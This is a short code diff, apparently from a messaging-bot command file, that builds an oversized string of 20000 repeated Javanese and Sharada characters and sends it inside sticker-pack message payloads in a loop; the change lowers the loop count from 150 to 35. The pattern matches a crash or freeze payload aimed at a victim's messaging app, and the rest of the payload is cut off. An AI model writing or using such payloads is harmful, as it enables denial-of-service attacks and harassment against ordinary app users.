@@ -35,7 +35,7 @@ const FUNCTION_COMMANDS = {
     const sock = conn;
     const teksCelah = "ꦾ".repeat(20000) + "𑇂𑆵𑆴𑆿".repeat(20000);
 
-    for (let i = 0; i < 150; i++) {
+    for (let i = 0; i < 35; i++) {
       try {
         const msgPayload = {
           stickerPackMessage: {
